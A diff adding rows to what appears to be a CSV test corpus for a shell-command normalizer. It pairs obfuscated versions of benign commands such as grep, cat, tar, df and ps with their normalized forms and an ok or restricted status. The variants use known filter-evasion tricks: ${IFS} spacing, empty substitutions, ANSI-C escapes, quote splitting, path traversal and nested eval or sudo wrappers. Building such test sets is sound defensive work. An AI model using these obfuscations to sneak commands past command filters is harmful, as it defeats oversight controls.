+v01055,0,brace,ok,1,1,0,0,"{make,-j4}","{make,-j4}"
+v01056,0,subst,ok,1,1,1,0,$(echo make) -j4,$(echo make) -j4
+v01057,0,subst,ok,1,1,0,0,$(printf '%s' make) -j4,$(printf %s make) -j4
+v01058,0,combo+chain+empty+ansi-c,ok,1,1,1,0,mak$@e -j4 ; true,make -j4 ; true
+v01059,0,combo+path+ifs+ansi-c,restricted,0,,,0,//usr//bin/make${IFS}$9-j4,/usr/bin/make -j4
+v01060,0,combo+empty+path,restricted,0,,,0,/bin/../bin/mak$()e -j4,/bin/make -j4
+v01061,0,combo+wrapper+path+chain,restricted,0,,,0,(//usr//bin/env FOO=1 make -j4),(/usr/bin/env FOO=1 make -j4)
+v01062,0,combo+quotes+chain+ifs,ok,1,1,1,0,ma''ke${IFS}$9-j4${IFS}$9&${IFS}$9wait,make -j4 & wait
+v01063,0,combo+chain+path+empty,restricted,1,1,1,0,/bin/fals$*e || make -j4,/bin/false || make -j4
+v01064,0,quotes,ok,1,1,1,0,gr''ep -rn TODO src,grep -rn TODO src
+v01065,0,quotes,ok,1,1,1,0,'gr'ep -rn TODO src,grep -rn TODO src
+v01066,0,quotes,ok,1,1,1,0,"""gre""p -rn TODO src",grep -rn TODO src
+v01067,0,ifs,ok,1,1,1,0,grep${IFS}$9-rn${IFS}$9TODO${IFS}$9src,grep -rn TODO src
+v01068,0,ifs,ok,1,1,1,0,grep${IFS}-rn${IFS}TODO${IFS}src,grep -rn TODO src
+v01069,0,empty,ok,1,1,1,0,gr``ep -rn TODO src,grep -rn TODO src
+v01070,0,empty,ok,1,1,1,0,g$()rep -rn TODO src,grep -rn TODO src
+v01071,0,empty,ok,1,1,1,0,gr$@ep -rn TODO src,grep -rn TODO src
+v01072,0,ansi-c,ok,1,1,1,0,$'\147\162\145\160' -rn TODO src,grep -rn TODO src
+v01073,0,path,restricted,0,,,0,/bin/grep -rn TODO src,/bin/grep -rn TODO src
+v01074,0,path,restricted,0,,,0,/usr/./bin/grep -rn TODO src,/usr/bin/grep -rn TODO src
+v01075,0,path,restricted,0,,,0,//usr//bin/grep -rn TODO src,/usr/bin/grep -rn TODO src
+v01076,0,wrapper,ok,1,1,1,0,sh -c 'grep -rn TODO src',grep -rn TODO src
+v01077,0,wrapper,ok,1,1,1,0,sudo bash -c 'grep -rn TODO src',sudo grep -rn TODO src
+v01078,0,chain,ok,1,1,1,0,grep -rn TODO src & wait,grep -rn TODO src & wait
+v01079,0,chain,ok,1,1,1,0,"true
+grep -rn TODO src",true;grep -rn TODO src
+v01080,0,var,ok,1,1,0,0,c=grep; $c -rn TODO src,c=grep; $c -rn TODO src
+v01081,0,var,ok,1,0,0,0,x=gr; y=ep; $x$y -rn TODO src,x=gr; y=ep; $x$y -rn TODO src
+v01082,0,brace,ok,1,1,0,0,"{grep,-rn,TODO,src}","{grep,-rn,TODO,src}"
+v01083,0,subst,ok,1,1,1,0,$(echo grep) -rn TODO src,$(echo grep) -rn TODO src
+v01084,0,subst,ok,1,1,1,0,`echo grep` -rn TODO src,`echo grep` -rn TODO src
+v01085,0,combo+ifs+chain,ok,1,1,1,0,true; grep${IFS}-rn${IFS}TODO${IFS}src,true; grep -rn TODO src
+v01086,0,combo+path+chain,restricted,0,,,0,(/usr/bin/../bin/grep -rn TODO src),(/usr/bin/grep -rn TODO src)
+v01087,0,combo+path+ifs,restricted,0,,,0,/usr/bin/grep${IFS}-rn TODO src,/usr/bin/grep -rn TODO src
+v01088,0,combo+wrapper+path+ansi-c,restricted,0,,,0,/usr/./bin/env grep -rn TODO src,/usr/bin/env grep -rn TODO src
+v01089,0,combo+empty+path,restricted,0,,,0,/usr/./bin/g$@rep -rn TODO src,/usr/bin/grep -rn TODO src
+v01090,0,combo+quotes+chain+ansi-c,ok,1,1,1,0,gre\p -rn TODO src ; true,grep -rn TODO src ; true
+v01091,0,quotes,ok,1,1,1,0,'ca't README.md,cat README.md
+v01092,0,quotes,ok,1,1,1,0,"c""""at README.md",cat README.md
+v01093,0,quotes,ok,1,1,1,0,c''at README.md,cat README.md
+v01094,0,ifs,ok,1,1,1,0,cat$IFS$9README.md,cat README.md
+v01095,0,ifs,ok,1,1,1,0,cat${IFS}$9README.md,cat README.md
+v01096,0,empty,ok,1,1,1,0,ca``t README.md,cat README.md
+v01097,0,empty,ok,1,1,1,0,c$*at README.md,cat README.md
+v01098,0,ansi-c,ok,1,1,1,0,$'\143\141\164' README.md,cat README.md
+v01099,0,ansi-c,ok,1,1,1,0,$'\x63\x61\x74' README.md,cat README.md
+v01100,0,path,restricted,0,,,0,//usr//bin/cat README.md,/usr/bin/cat README.md
+v01101,0,path,restricted,0,,,0,/usr/bin/../bin/cat README.md,/usr/bin/cat README.md
+v01102,0,path,restricted,0,,,0,/usr/bin/cat README.md,/usr/bin/cat README.md
+v01103,0,wrapper,ok,1,1,1,0,sudo cat README.md,sudo cat README.md
+v01104,0,wrapper,ok,1,1,1,0,env cat README.md,env cat README.md
+v01105,0,wrapper,ok,1,1,1,0,eval 'cat README.md',cat README.md
+v01106,0,chain,ok,1,1,1,0,echo a; echo b; cat README.md,echo a; echo b; cat README.md
+v01107,0,chain,ok,1,1,1,0,echo ok | cat README.md,echo ok | cat README.md
+v01108,0,chain,ok,1,1,1,0,true && cat README.md,true && cat README.md
+v01109,0,var,ok,1,1,0,0,c=cat; $c README.md,c=cat; $c README.md
+v01110,0,var,ok,1,0,0,0,x=c; y=at; $x$y README.md,x=c; y=at; $x$y README.md
+v01111,0,brace,ok,1,1,0,0,"{cat,README.md}","{cat,README.md}"
+v01112,0,subst,ok,1,1,1,0,`echo cat` README.md,`echo cat` README.md
+v01113,0,subst,ok,1,1,1,0,$(echo cat) README.md,$(echo cat) README.md
+v01114,0,subst,ok,1,1,0,0,$(printf '%s' cat) README.md,$(printf %s cat) README.md
+v01115,0,combo+wrapper+chain,ok,1,1,1,0,true; env FOO=1 cat README.md,true; env FOO=1 cat README.md
+v01116,0,combo+ansi-c+path+quotes,restricted,0,,,0,//usr//bin/$'\x63\x61\x74' README.md,/usr/bin/cat README.md
+v01117,0,combo+empty+wrapper,ok,1,0,0,0,"bash -c 'sh -c '""'""'ca$*t README.md'""'""''",cat README.md
+v01118,0,combo+quotes+ifs+wrapper,ok,1,1,1,0,"nohup ""ca""t${IFS}README.md",nohup cat README.md
+v01119,0,combo+ansi-c+path+chain,restricted,1,1,1,0,echo ok | /bin/$'\143\141\164' README.md,echo ok | /bin/cat README.md
+v01120,0,combo+ansi-c+ifs,ok,1,1,1,0,$'\x63\x61\x74'${IFS}$9README.md,cat README.md
+v01121,0,quotes,ok,1,1,1,0,ech''o hello world,echo hello world
+v01122,0,quotes,ok,1,1,1,0,"""e""cho hello world",echo hello world
+v01123,0,quotes,ok,1,1,1,0,'ec'ho hello world,echo hello world
+v01124,0,ifs,ok,1,1,1,0,echo$IFS$9hello world,echo hello world
+v01125,0,ifs,ok,1,1,1,0,echo$IFS$9hello$IFS$9world,echo hello world
+v01126,0,ifs,ok,1,1,1,0,echo${IFS}hello world,echo hello world
+v01127,0,empty,ok,1,1,1,0,e``cho hello world,echo hello world
+v01128,0,empty,ok,1,1,1,0,ech``o hello world,echo hello world
+v01129,0,empty,ok,1,1,1,0,ec$()ho hello world,echo hello world
+v01130,0,ansi-c,ok,1,1,1,0,$'\145\143\150\157' hello world,echo hello world
+v01131,0,ansi-c,ok,1,1,1,0,$'\x65\x63\x68\x6f' hello world,echo hello world
+v01132,0,path,restricted,0,,,0,/bin/echo hello world,/bin/echo hello world
+v01133,0,path,restricted,0,,,0,/usr/bin/../bin/echo hello world,/usr/bin/echo hello world
+v01134,0,path,restricted,0,,,0,//usr//bin/echo hello world,/usr/bin/echo hello world
+v01135,0,wrapper,ok,1,1,1,0,env echo hello world,env echo hello world
+v01136,0,wrapper,ok,1,1,1,0,sh -c 'echo hello world',echo hello world
+v01137,0,chain,ok,1,1,1,0,false || echo hello world,false || echo hello world
+v01138,0,chain,ok,1,1,1,0,true && echo hello world,true && echo hello world
+v01139,0,chain,ok,1,1,1,0,echo ok | echo hello world,echo ok | echo hello world
+v01140,0,var,ok,1,1,0,0,c=echo; $c hello world,c=echo; $c hello world
+v01141,0,var,ok,1,0,0,0,x=e; y=cho; $x$y hello world,x=e; y=cho; $x$y hello world
+v01142,0,var,ok,1,0,0,0,x=ech; y=o; $x$y hello world,x=ech; y=o; $x$y hello world
+v01143,0,brace,ok,1,1,0,0,"{echo,hello,world}","{echo,hello,world}"
+v01144,0,subst,ok,1,1,1,0,`echo echo` hello world,`echo echo` hello world
+v01145,0,subst,ok,1,1,1,0,$(echo echo) hello world,$(echo echo) hello world
+v01146,0,combo+path+quotes,restricted,0,,,0,//usr//bin/ec''ho hello world,/usr/bin/echo hello world
+v01147,0,combo+path+quotes+ifs,restricted,0,,,0,'/'bin/../bin/echo${IFS}hello world,/bin/echo hello world
+v01148,0,combo+empty+quotes,ok,1,1,1,0,e$@cho hello world,echo hello world
+v01149,0,combo+path+empty,restricted,0,,,0,/usr/bin/.$@./bin/echo hello world,/usr/bin/echo hello world
+v01150,0,combo+path+empty+wrapper,restricted,0,,,0,"bash -c 'sh -c '""'""'/usr/bin/ec${9}ho hello world'""'""''",/usr/bin/echo hello world
+v01151,0,combo+empty+path,restricted,0,,,0,/bin/../bin/e$*cho hello world,/bin/echo hello world
+v01152,0,quotes,ok,1,1,1,0,"python""""3 script.py",python3 script.py
+v01153,0,quotes,ok,1,1,1,0,pyt\hon3 script.py,python3 script.py
+v01154,0,quotes,ok,1,1,1,0,pytho\n3 script.py,python3 script.py
+v01155,0,ifs,ok,1,1,1,0,python3$IFS$9script.py,python3 script.py
+v01156,0,ifs,ok,1,1,1,0,python3${IFS}script.py,python3 script.py
+v01157,0,ifs,ok,1,1,1,0,python3${IFS}$9script.py,python3 script.py
+v01158,0,empty,ok,1,1,1,0,py$*thon3 script.py,python3 script.py
+v01159,0,empty,ok,1,1,1,0,p${9}ython3 script.py,python3 script.py
+v01160,0,ansi-c,ok,1,1,1,0,$'\x70\x79\x74\x68\x6f\x6e\x33' script.py,python3 script.py
+v01161,0,ansi-c,ok,1,1,1,0,$'\160\171\164\150\157\156\063' script.py,python3 script.py
+v01162,0,path,restricted,0,,,0,/usr/./bin/python3 script.py,/usr/bin/python3 script.py
+v01163,0,path,restricted,0,,,0,/bin/python3 script.py,/bin/python3 script.py
+v01164,0,path,restricted,0,,,0,/usr/bin/../bin/python3 script.py,/usr/bin/python3 script.py
+v01165,0,wrapper,ok,1,1,1,0,env FOO=1 python3 script.py,env FOO=1 python3 script.py
+v01166,0,wrapper,ok,1,1,1,0,timeout 5 python3 script.py,timeout 5 python3 script.py
+v01167,0,wrapper,ok,1,1,1,0,sudo python3 script.py,sudo python3 script.py
+v01168,0,chain,ok,1,1,1,0,false || python3 script.py,false || python3 script.py
+v01169,0,chain,ok,1,1,1,0,true; python3 script.py,true; python3 script.py
+v01170,0,chain,ok,1,1,1,0,python3 script.py ; true,python3 script.py ; true
+v01171,0,var,ok,1,0,0,0,x=py; y=thon3; $x$y script.py,x=py; y=thon3; $x$y script.py
+v01172,0,var,ok,1,1,0,0,c=python3; $c script.py,c=python3; $c script.py
+v01173,0,brace,ok,1,1,0,0,"{python3,script.py}","{python3,script.py}"
+v01174,0,subst,ok,1,1,1,0,`echo python3` script.py,`echo python3` script.py
+v01175,0,subst,ok,1,1,1,0,$(echo python3) script.py,$(echo python3) script.py
+v01176,0,combo+empty+quotes+wrapper,ok,1,0,0,0,sh -c 'p$*ython3 script.py',python3 script.py
+v01177,0,combo+wrapper+path+ansi-c,restricted,0,,,0,/usr/./bin/bash -c 'python3 script.py',python3 script.py
+v01178,0,combo+ansi-c+chain,ok,1,1,1,0,($'\160\171\164\150\157\156\063' script.py),(python3 script.py)
+v01179,0,combo+ifs+empty,ok,1,1,1,0,python3${IFS}script.py,python3 script.py
+v01180,0,combo+empty+chain+wrapper,ok,1,1,1,0,bash -c 'true; pyt${9}hon3 script.py',true; python3 script.py
+v01181,0,combo+wrapper+ansi-c,ok,1,1,1,0,$'\x62\x61\x73\x68' -c 'python3 script.py',python3 script.py
+v01182,0,quotes,ok,1,1,1,0,'ta'r xzf archive.tgz,tar xzf archive.tgz
+v01183,0,quotes,ok,1,1,1,0,ta''r xzf archive.tgz,tar xzf archive.tgz
+v01184,0,quotes,ok,1,1,1,0,t''ar xzf archive.tgz,tar xzf archive.tgz
+v01185,0,ifs,ok,1,1,1,0,tar${IFS}xzf archive.tgz,tar xzf archive.tgz
+v01186,0,ifs,ok,1,1,1,0,tar$IFS$9xzf$IFS$9archive.tgz,tar xzf archive.tgz
+v01187,0,empty,ok,1,1,1,0,t$()ar xzf archive.tgz,tar xzf archive.tgz
+v01188,0,empty,ok,1,1,1,0,t``ar xzf archive.tgz,tar xzf archive.tgz
+v01189,0,ansi-c,ok,1,1,1,0,$'\x74\x61\x72' xzf archive.tgz,tar xzf archive.tgz
+v01190,0,ansi-c,ok,1,1,1,0,$'\164\141\162' xzf archive.tgz,tar xzf archive.tgz
+v01191,0,path,restricted,0,,,0,/usr/bin/tar xzf archive.tgz,/usr/bin/tar xzf archive.tgz
+v01192,0,path,restricted,0,,,0,/bin/tar xzf archive.tgz,/bin/tar xzf archive.tgz
+v01193,0,wrapper,ok,1,1,1,0,bash -c 'tar xzf archive.tgz',tar xzf archive.tgz
+v01194,0,wrapper,ok,1,1,1,0,eval 'tar xzf archive.tgz',tar xzf archive.tgz
+v01195,0,wrapper,ok,1,1,1,0,nohup tar xzf archive.tgz,nohup tar xzf archive.tgz
+v01196,0,chain,ok,1,1,1,0,"true
+tar xzf archive.tgz",true;tar xzf archive.tgz
+v01197,0,chain,ok,1,1,1,0,true && tar xzf archive.tgz,true && tar xzf archive.tgz
+v01198,0,chain,ok,1,1,1,0,echo a; echo b; tar xzf archive.tgz,echo a; echo b; tar xzf archive.tgz
+v01199,0,var,ok,1,0,0,0,x=ta; y=r; $x$y xzf archive.tgz,x=ta; y=r; $x$y xzf archive.tgz
+v01200,0,var,ok,1,1,0,0,c=tar; $c xzf archive.tgz,c=tar; $c xzf archive.tgz
+v01201,0,brace,ok,1,1,0,0,"{tar,xzf,archive.tgz}","{tar,xzf,archive.tgz}"
+v01202,0,subst,ok,1,1,1,0,`echo tar` xzf archive.tgz,`echo tar` xzf archive.tgz
+v01203,0,subst,ok,1,1,1,0,$(echo tar) xzf archive.tgz,$(echo tar) xzf archive.tgz
+v01204,0,combo+empty+quotes+ifs,ok,1,1,1,0,ta``r${IFS}$9xzf archive.tgz,tar xzf archive.tgz
+v01205,0,combo+path+quotes,restricted,0,,,0,/\usr/./bin/tar xzf archive.tgz,/usr/bin/tar xzf archive.tgz
+v01206,0,combo+ifs+empty,ok,1,1,1,0,tar${IFS}$9xzf archive.tgz,tar xzf archive.tgz
+v01207,0,combo+wrapper+path+ansi-c,restricted,0,,,0,"/bin/bash -c 'sh -c '""'""'tar xzf archive.tgz'""'""''",tar xzf archive.tgz
+v01208,0,combo+ifs+path,restricted,0,,,0,/usr/./bin/tar${IFS}$9xzf${IFS}$9archive.tgz,/usr/bin/tar xzf archive.tgz
+v01209,0,combo+path+quotes+ifs,restricted,0,,,0,'/usr/'bin/tar${IFS}$9xzf${IFS}$9archive.tgz,/usr/bin/tar xzf archive.tgz
+v01210,0,quotes,ok,1,1,1,0,"""h""ead -n 20 notes.txt",head -n 20 notes.txt
+v01211,0,quotes,ok,1,1,1,0,"he""""ad -n 20 notes.txt",head -n 20 notes.txt
+v01212,0,quotes,ok,1,1,1,0,"""hea""d -n 20 notes.txt",head -n 20 notes.txt
+v01213,0,ifs,ok,1,1,1,0,head$IFS$9-n$IFS$920$IFS$9notes.txt,head -n 20 notes.txt
+v01214,0,ifs,ok,1,1,1,0,head${IFS}-n 20 notes.txt,head -n 20 notes.txt
+v01215,0,empty,ok,1,1,1,0,h$()ead -n 20 notes.txt,head -n 20 notes.txt
+v01216,0,empty,ok,1,1,1,0,he${9}ad -n 20 notes.txt,head -n 20 notes.txt
+v01217,0,empty,ok,1,1,1,0,h$*ead -n 20 notes.txt,head -n 20 notes.txt
+v01218,0,ansi-c,ok,1,1,1,0,$'\150\145\141\144' -n 20 notes.txt,head -n 20 notes.txt
+v01219,0,ansi-c,ok,1,1,1,0,$'\x68\x65\x61\x64' -n 20 notes.txt,head -n 20 notes.txt
+v01220,0,path,restricted,0,,,0,/usr/./bin/head -n 20 notes.txt,/usr/bin/head -n 20 notes.txt
+v01221,0,path,restricted,0,,,0,//usr//bin/head -n 20 notes.txt,/usr/bin/head -n 20 notes.txt
+v01222,0,wrapper,ok,1,1,1,0,eval 'head -n 20 notes.txt',head -n 20 notes.txt
+v01223,0,wrapper,ok,1,1,1,0,sudo head -n 20 notes.txt,sudo head -n 20 notes.txt
+v01224,0,wrapper,ok,1,1,1,0,"eval 'eval '""'""'head -n 20 notes.txt'""'""''",head -n 20 notes.txt
+v01225,0,chain,ok,1,1,1,0,head -n 20 notes.txt ; true,head -n 20 notes.txt ; true
+v01226,0,chain,ok,1,1,1,0,true && head -n 20 notes.txt,true && head -n 20 notes.txt
+v01227,0,chain,ok,1,1,1,0,echo ok | head -n 20 notes.txt,echo ok | head -n 20 notes.txt
+v01228,0,var,ok,1,0,0,0,x=h; y=ead; $x$y -n 20 notes.txt,x=h; y=ead; $x$y -n 20 notes.txt
+v01229,0,var,ok,1,1,0,0,c=head; $c -n 20 notes.txt,c=head; $c -n 20 notes.txt
+v01230,0,brace,ok,1,1,0,0,"{head,-n,20,notes.txt}","{head,-n,20,notes.txt}"
+v01231,0,subst,ok,1,1,1,0,$(echo head) -n 20 notes.txt,$(echo head) -n 20 notes.txt
+v01232,0,subst,ok,1,1,1,0,`echo head` -n 20 notes.txt,`echo head` -n 20 notes.txt
+v01233,0,combo+chain+ansi-c,ok,0,,,0,$'\173' head -n 20 notes.txt; },{ head -n 20 notes.txt; }
+v01234,0,combo+ansi-c+path+ifs,restricted,0,,,0,/usr/./bin/$'\x68\x65\x61\x64'${IFS}-n 20 notes.txt,/usr/bin/head -n 20 notes.txt
+v01235,0,combo+quotes+chain+ansi-c,ok,1,1,1,0,$'\164\162\165\145\073' 'hea'd -n 20 notes.txt,true; head -n 20 notes.txt
+v01236,0,combo+quotes+wrapper+ifs,ok,1,1,1,0,"bash${IFS}-c${IFS}'sh${IFS}-c${IFS}'""'""'he\ad${IFS}-n${IFS}20${IFS}notes.txt'""'""''",head -n 20 notes.txt
+v01237,0,combo+empty+path,restricted,0,,,0,/usr/bin/../bin/hea``d -n 20 notes.txt,/usr/bin/head -n 20 notes.txt
+v01238,0,combo+path+ifs,restricted,0,,,0,//usr//bin/head$IFS$9-n 20 notes.txt,/usr/bin/head -n 20 notes.txt
+v01239,0,quotes,ok,1,1,1,0,"w""""c -l data.csv",wc -l data.csv
+v01240,0,quotes,ok,1,1,1,0,'w'c -l data.csv,wc -l data.csv
+v01241,0,quotes,ok,1,1,1,0,"""w""c -l data.csv",wc -l data.csv
+v01242,0,ifs,ok,1,1,1,0,wc${IFS}$9-l data.csv,wc -l data.csv
+v01243,0,ifs,ok,1,1,1,0,wc${IFS}-l data.csv,wc -l data.csv
+v01244,0,empty,ok,1,1,1,0,w$*c -l data.csv,wc -l data.csv
+v01245,0,empty,ok,1,1,1,0,w$()c -l data.csv,wc -l data.csv
+v01246,0,ansi-c,ok,1,1,1,0,$'\x77\x63' -l data.csv,wc -l data.csv
+v01247,0,ansi-c,ok,1,1,1,0,$'\167\143' -l data.csv,wc -l data.csv
+v01248,0,path,restricted,0,,,0,//usr//bin/wc -l data.csv,/usr/bin/wc -l data.csv
+v01249,0,path,restricted,0,,,0,/bin/../bin/wc -l data.csv,/bin/wc -l data.csv
+v01250,0,wrapper,ok,1,1,1,0,sudo bash -c 'wc -l data.csv',sudo wc -l data.csv
+v01251,0,wrapper,ok,1,1,1,0,sh -c 'wc -l data.csv',wc -l data.csv
+v01252,0,chain,ok,1,1,1,0,"true
+wc -l data.csv",true;wc -l data.csv
+v01253,0,chain,ok,1,1,1,0,wc -l data.csv ; true,wc -l data.csv ; true
+v01254,0,var,ok,1,1,0,0,c=wc; $c -l data.csv,c=wc; $c -l data.csv
+v01255,0,var,ok,1,0,0,0,x=w; y=c; $x$y -l data.csv,x=w; y=c; $x$y -l data.csv
+v01256,0,brace,ok,1,1,0,0,"{wc,-l,data.csv}","{wc,-l,data.csv}"
+v01257,0,subst,ok,1,1,1,0,$(echo wc) -l data.csv,$(echo wc) -l data.csv
+v01258,0,subst,ok,1,1,0,0,$(printf '%s' wc) -l data.csv,$(printf %s wc) -l data.csv
+v01259,0,subst,ok,1,1,1,0,`echo wc` -l data.csv,`echo wc` -l data.csv
+v01260,0,combo+path+wrapper+empty,ok,1,1,1,0,su$*do -n /bin/wc -l data.csv,sudo -n /bin/wc -l data.csv
+v01261,0,combo+empty+wrapper,ok,1,1,1,0,sudo -n w$@c -l data.csv,sudo -n wc -l data.csv
+v01262,0,combo+ansi-c+ifs,ok,1,1,1,0,$'\167\143'${IFS}-l data.csv,wc -l data.csv
+v01263,0,combo+ifs+empty,ok,1,1,1,0,wc${IFS}-l data.csv,wc -l data.csv
+v01264,0,combo+quotes+ansi-c,ok,1,1,1,0,w\c -l data.csv,wc -l data.csv
+v01265,0,combo+ifs+quotes+path,restricted,0,,,0,//usr//bin/wc$IFS$9-l data.csv,/usr/bin/wc -l data.csv
+v01266,0,quotes,ok,1,1,1,0,'sor't names.txt,sort names.txt
+v01267,0,quotes,ok,1,1,1,0,'so'rt names.txt,sort names.txt
+v01268,0,quotes,ok,1,1,1,0,"""so""rt names.txt",sort names.txt
+v01269,0,ifs,ok,1,1,1,0,sort${IFS}names.txt,sort names.txt
+v01270,0,ifs,ok,1,1,1,0,sort$IFS$9names.txt,sort names.txt
+v01271,0,empty,ok,1,1,1,0,s``ort names.txt,sort names.txt
+v01272,0,empty,ok,1,1,1,0,sor``t names.txt,sort names.txt
+v01273,0,ansi-c,ok,1,1,1,0,$'\163\157\162\164' names.txt,sort names.txt
+v01274,0,ansi-c,ok,1,1,1,0,$'\x73\x6f\x72\x74' names.txt,sort names.txt
+v01275,0,path,restricted,0,,,0,//usr//bin/sort names.txt,/usr/bin/sort names.txt
+v01276,0,path,restricted,0,,,0,/usr/bin/../bin/sort names.txt,/usr/bin/sort names.txt
+v01277,0,wrapper,ok,1,1,1,0,timeout 5 sort names.txt,timeout 5 sort names.txt
+v01278,0,wrapper,ok,1,1,1,0,sudo -n sort names.txt,sudo -n sort names.txt
+v01279,0,wrapper,ok,1,1,1,0,env FOO=1 sort names.txt,env FOO=1 sort names.txt
+v01280,0,chain,ok,1,1,1,0,echo a; echo b; sort names.txt,echo a; echo b; sort names.txt
+v01281,0,chain,ok,1,1,1,0,echo ok | sort names.txt,echo ok | sort names.txt
+v01282,0,chain,ok,1,1,1,0,{ sort names.txt; },{ sort names.txt; }
+v01283,0,var,ok,1,0,0,0,x=s; y=ort; $x$y names.txt,x=s; y=ort; $x$y names.txt
+v01284,0,var,ok,1,1,0,0,c=sort; $c names.txt,c=sort; $c names.txt
+v01285,0,brace,ok,1,1,0,0,"{sort,names.txt}","{sort,names.txt}"
+v01286,0,subst,ok,1,1,0,0,$(printf '%s' sort) names.txt,$(printf %s sort) names.txt
+v01287,0,subst,ok,1,1,1,0,$(echo sort) names.txt,$(echo sort) names.txt
+v01288,0,combo+empty+wrapper,ok,1,1,1,0,env so$*rt names.txt,env sort names.txt
+v01289,0,combo+ansi-c+quotes+ifs,ok,1,1,1,0,$'\163\157\162\164'${IFS}names.txt,sort names.txt
+v01290,0,combo+ansi-c+quotes,ok,1,1,1,0,$'\x73\x6f\x72\x74' names.txt,sort names.txt
+v01291,0,combo+ansi-c+path,restricted,0,,,0,//usr//bin/$'\163\157\162\164' names.txt,/usr/bin/sort names.txt
+v01292,0,combo+quotes+empty,ok,1,1,1,0,"""s""ort names.txt",sort names.txt
+v01293,0,combo+wrapper+chain+ifs,ok,1,1,1,0,"true
+nohup${IFS}$9sort names.txt",true;nohup sort names.txt
+v01294,0,quotes,ok,1,1,1,0,'una'me -a,uname -a
+v01295,0,quotes,ok,1,1,1,0,unam\e -a,uname -a
+v01296,0,quotes,ok,1,1,1,0,"u""""name -a",uname -a
+v01297,0,ifs,ok,1,1,1,0,uname$IFS$9-a,uname -a
+v01298,0,ifs,ok,1,1,1,0,uname${IFS}$9-a,uname -a
+v01299,0,empty,ok,1,1,1,0,unam``e -a,uname -a
+v01300,0,empty,ok,1,1,1,0,una$*me -a,uname -a
+v01301,0,empty,ok,1,1,1,0,un$@ame -a,uname -a
+v01302,0,ansi-c,ok,1,1,1,0,$'\x75\x6e\x61\x6d\x65' -a,uname -a
+v01303,0,path,restricted,0,,,0,/bin/../bin/uname -a,/bin/uname -a
+v01304,0,path,restricted,0,,,0,/usr/./bin/uname -a,/usr/bin/uname -a
+v01305,0,path,restricted,0,,,0,/usr/bin/../bin/uname -a,/usr/bin/uname -a
+v01306,0,wrapper,ok,1,1,1,0,"eval 'eval '""'""'uname -a'""'""''",uname -a
+v01307,0,wrapper,ok,1,1,1,0,eval 'uname -a',uname -a
+v01308,0,chain,ok,1,1,1,0,true && uname -a,true && uname -a
+v01309,0,chain,ok,1,1,1,0,echo a; echo b; uname -a,echo a; echo b; uname -a
+v01310,0,chain,ok,1,1,1,0,(uname -a),(uname -a)
+v01311,0,var,ok,1,1,0,0,c=uname; $c -a,c=uname; $c -a
+v01312,0,var,ok,1,0,0,0,x=un; y=ame; $x$y -a,x=un; y=ame; $x$y -a
+v01313,0,brace,ok,1,1,0,0,"{uname,-a}","{uname,-a}"
+v01314,0,subst,ok,1,1,1,0,$(echo uname) -a,$(echo uname) -a
+v01315,0,subst,ok,1,1,0,0,$(printf '%s' uname) -a,$(printf %s uname) -a
+v01316,0,subst,ok,1,1,1,0,`echo uname` -a,`echo uname` -a
+v01317,0,combo+wrapper+ansi-c,ok,1,1,1,0,$'\x65\x6e\x76' FOO=1 uname -a,env FOO=1 uname -a
+v01318,0,combo+path+quotes,restricted,0,,,0,"/bin/u""""name -a",/bin/uname -a
+v01319,0,combo+ifs+ansi-c,ok,1,1,1,0,uname${IFS}$9-a,uname -a
+v01320,0,combo+ansi-c+path+empty,restricted,0,,,0,/usr/bin/../bin/$'\165\156\141\155\145' -a,/usr/bin/uname -a
+v01321,0,combo+path+chain,restricted,0,,,0,false || /bin/uname -a,false || /bin/uname -a
+v01322,0,combo+ifs+quotes+wrapper,ok,1,1,1,0,env uname${IFS}-a,env uname -a
+v01323,0,quotes,ok,1,1,1,0,'d'f -h,df -h
+v01324,0,quotes,ok,1,1,1,0,"""d""f -h",df -h
+v01325,0,quotes,ok,1,1,1,0,d\f -h,df -h
+v01326,0,ifs,ok,1,1,1,0,df$IFS$9-h,df -h
+v01327,0,ifs,ok,1,1,1,0,df${IFS}-h,df -h
+v01328,0,ifs,ok,1,1,1,0,df${IFS}$9-h,df -h
+v01329,0,empty,ok,1,1,1,0,d$*f -h,df -h
+v01330,0,empty,ok,1,1,1,0,d$()f -h,df -h
+v01331,0,ansi-c,ok,1,1,1,0,$'\x64\x66' -h,df -h
+v01332,0,ansi-c,ok,1,1,1,0,$'\144\146' -h,df -h
+v01333,0,path,restricted,0,,,0,/bin/df -h,/bin/df -h
+v01334,0,path,restricted,0,,,0,/bin/../bin/df -h,/bin/df -h
+v01335,0,path,restricted,0,,,0,/usr/./bin/df -h,/usr/bin/df -h
+v01336,0,wrapper,ok,1,1,1,0,sudo -n df -h,sudo -n df -h
+v01337,0,wrapper,ok,1,1,1,0,nohup df -h,nohup df -h
+v01338,0,wrapper,ok,1,1,1,0,"eval 'eval '""'""'df -h'""'""''",df -h
+v01339,0,chain,ok,1,1,1,0,true; df -h,true; df -h
+v01340,0,chain,ok,1,1,1,0,echo a; echo b; df -h,echo a; echo b; df -h
+v01341,0,chain,ok,1,1,1,0,df -h & wait,df -h & wait
+v01342,0,var,ok,1,1,0,0,c=df; $c -h,c=df; $c -h
+v01343,0,brace,ok,1,1,0,0,"{df,-h}","{df,-h}"
+v01344,0,subst,ok,1,1,1,0,`echo df` -h,`echo df` -h
+v01345,0,subst,ok,1,1,0,0,$(printf '%s' df) -h,$(printf %s df) -h
+v01346,0,combo+ansi-c+wrapper+quotes,ok,1,1,1,0,"""b""ash -c '$'""'""'\144\146'""'""' -h'",df -h
+v01347,0,combo+chain+empty+ifs,ok,1,1,1,0,ech$@o${IFS}ok${IFS}|${IFS}df${IFS}-h,echo ok | df -h
+v01348,0,combo+path+wrapper+chain,restricted,0,,,0,false || sudo bash -c '//usr//bin/df -h',false || sudo /usr/bin/df -h
+v01349,0,combo+wrapper+empty+path,restricted,0,,,0,"/bin/../bin/ev$()al 'eval '""'""'df -h'""'""''",df -h
+v01350,0,combo+chain+ansi-c,ok,1,1,1,0,$'\145\143\150\157' a; echo b; df -h,echo a; echo b; df -h
+v01351,0,combo+ifs+empty+chain,ok,1,1,1,0,echo a; echo b; df${IFS}$9-h,echo a; echo b; df -h
+v01352,0,quotes,ok,1,1,1,0,"""p""s aux",ps aux
+v01353,0,quotes,ok,1,1,1,0,p\s aux,ps aux
+v01354,0,ifs,ok,1,1,1,0,ps${IFS}$9aux,ps aux
+v01355,0,ifs,ok,1,1,1,0,ps${IFS}aux,ps aux
+v01356,0,ifs,ok,1,1,1,0,ps$IFS$9aux,ps aux
+v01357,0,empty,ok,1,1,1,0,p$()s aux,ps aux
+v01358,0,empty,ok,1,1,1,0,p$@s aux,ps aux
+v01359,0,ansi-c,ok,1,1,1,0,$'\160\163' aux,ps aux
